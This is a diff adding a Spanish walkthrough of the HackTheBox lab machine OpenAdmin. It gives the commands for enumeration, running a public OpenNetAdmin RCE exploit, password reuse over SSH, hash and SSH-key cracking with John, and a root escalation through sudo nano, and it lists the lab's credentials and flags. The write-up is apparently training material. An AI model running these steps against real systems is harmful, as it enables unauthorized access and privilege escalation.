@@ -1,0 +1,182 @@
+IP > 10.129.105.190
+
+1️⃣ Enumerar los servicios con NMAP
+
+    sudo nmap -sVC 10.129.105.190 -Pn
+
+        PORT   STATE SERVICE VERSION
+        22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+        | ssh-hostkey: 
+        |   2048 4b:98:df:85:d1:7e:f0:3d:da:48:cd:bc:92:00:b7:54 (RSA)
+        |   256 dc:eb:3d:c9:44:d1:18:b1:22:b4:cf:de:bd:6c:7a:54 (ECDSA)
+        |_  256 dc:ad:ca:3c:11:31:5b:6f:e6:a4:89:34:7c:9b:e5:50 (ED25519)
+        80/tcp open  http    Apache httpd 2.4.29 ((Ubuntu))
+        |_http-server-header: Apache/2.4.29 (Ubuntu)
+        |_http-title: Apache2 Ubuntu Default Page: It works
+        Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+2️⃣ Añadir el nombre del dominio a la IP
+
+    sudo nano /etc/hosts
+
+        10.129.105.190 openAdmin.htb
+
+3️⃣ Abrir en el navegador la uri del puerto 80 
+
+    Nos devuelve la página principal de Apache
+
+4️⃣ Enumerar los posibles directorios 
+
+    gobuster dir -u http://10.129.105.190 -w /usr/share/wordlists/dirb/common.txt
+
+        .hta                 (Status: 403) [Size: 279]
+        .htaccess            (Status: 403) [Size: 279]
+        .htpasswd            (Status: 403) [Size: 279]
+        artwork              (Status: 301) [Size: 318] [--> http://10.129.105.190/artwork/]
+        Progress: 1636 / 4613 (35.46%)
+        index.html           (Status: 200) [Size: 10918]
+        music                (Status: 301) [Size: 316] [--> http://10.129.105.190/music/]
+        server-status        (Status: 403) [Size: 279]
+
+5️⃣ Abrir http://10.129.105.190/artwork/
+
+    Se encuentra un usuario llamado Craig Stephen
+
+    El administrador se llama Admin
+
+6️⃣ Abrir http://10.129.105.190/music/
+    
+    Al pulsar "Login" nos redirige a http://openadmin.htb/ona/
+
+    Versión v18.1.1
+    
+7️⃣ Buscar un exploit para ona
+
+    https://github.com/amriunix/ona-rce/tree/master
+
+    Nos descargamos el exploit y ejecutamos el siguiente comando: 
+
+        python3 script.py exploit http://10.129.105.190/ona/
+
+    Y así podremos ver los directorios que tiene  
+
+8️⃣ Buscar datos para conectarnos a la base de datos 
+
+    cat /opt/ona/www/local/config/database_settings.inc.php
+
+        'db_type' => 'mysqli',
+        'db_host' => 'localhost',
+        'db_login' => 'ona_sys',
+        'db_passwd' => 'n1nj4W4rri0R!',
+        'db_database' => 'ona_default',
+        'db_debug' => false,
+
+9️⃣ Conectarse por SSH con los usuarios encontrados y probar con la contraseña 
+
+    ssh jimmy@10.129.105.190 
+    n1nj4W4rri0R!
+
+1️⃣0️⃣ Conectarnos a la base de datos desde el usuario jimmy
+
+    mysql -h 127.0.0.1 -u ona_sys -p'n1nj4W4rri0R!' ona_default
+
+    SHOW DATABASES;
+
+    USE ona_default;
+
+    SHOW TABLES;
+
+    DESCRIBE users;
+
+    SELECT * FROM users;
+
+        username > admin
+        password > 21232f297a57a5a743894a0e4a801fc3 (MD5) > admin
+
+1️⃣1️⃣ Obtención de la contraseña de index.php
+
+    En /var/www/internal/index.php se puede ver la contraseña de jimmy codificada en MD5
+
+        00e302ccdcf1c60b8ad50ea50cf72b939705f49f40f0dc658801b4680b7d758eebdc2e9f9ba8ba3ef8a8bb9a796d34ba2e856838ee9bdde852b8ec3b3a0523b1
+
+    Desde la web de crackstation, podemos desencriptarla y el resultado es: 
+
+        Revealed
+
+1️⃣2️⃣ Acceso a la aplicación de forma remota mediante el reenvío de puertos SSH
+
+    En otra terminal, ejecutamos el siguiente comando:
+
+        ssh -L 1338:127.0.0.1:52846 jimmy@10.129.105.190
+        Pass > n1nj4W4rri0R!
+
+    Y en el navegador abrimos la siguiente ruta: 
+
+        http://127.0.0.1:1338
+
+    E iniciamos sesión con las siguientes credenciales: 
+
+        User > jimmy
+        Pass > Revealed
+
+    Esto genera una clave privada RSA, la cual la copiaremos en el siguiente archivo:
+
+        nano id_rsa
+
+            desde -----BEGIN RSA PRIVATE KEY----- hasta -----END RSA PRIVATE KEY-----
+
+    Ajustamos los permisos: 
+
+        chmod 600 id_rsa
+
+    convertir la clave privada a formato hash (en Kali):
+
+        ssh2john id_rsa > id_rsa_hash.txt
+
+    Crackear con John usando rockyou:
+
+        john --wordlist=/usr/share/wordlists/rockyou.txt id_rsa_hash.txt
+
+    Esperar a que termine (puede tardar unos segundos o minutos). Cuando acabe, mira el resultado:
+
+        john --show id_rsa_hash.txt
+
+1️⃣3️⃣ Conectarse mediante SSH al usuario de joanna
+
+    ssh -i id_rsa joanna@10.129.105.190
+    bloodninjas
+
+1️⃣3️⃣ Obtener la user.txt
+
+    21fcd38f77785cc7dc3310eb18f4cc14
+
+1️⃣4️⃣ Escalada de privilegios con LinPEAS
+
+    Detectar comandos peligrosos con sudo -l
+
+        Matching Defaults entries for joanna on openadmin:
+            env_keep+="LANG LANGUAGE LINGUAS LC_* _XKB_CHARSET",
+            env_keep+="XAPPLRESDIR XFILESEARCHPATH XUSERFILESEARCHPATH",
+            secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin,
+            mail_badpass
+
+        User joanna may run the following commands on openadmin:
+            (ALL) NOPASSWD: /bin/nano /opt/priv
+
+1️⃣5️⃣ Obtener acceso al administrador del servidor
+
+    sudo -u root /bin/nano /opt/priv
+
+1️⃣6️⃣ En el editor de texto, realizar los siguientes pasos:
+
+    Nano permite insertar archivos externos en el archivo actual mediante el atajo Ctrl + R.
+
+    El comando revela que podemos ejecutar comandos del sistema usando ^X. Pulsa Ctrl + X e introduce el siguiente comando para abrir una consola.
+
+    Introducir el comando > reset; sh 1>&0 2>&0
+
+    Y estaríamos dentro de root
+
+1️⃣7️⃣ Obtenemos la root.txt
+
+    1ae548dc88f4b6bab7352f9e0d3a0878
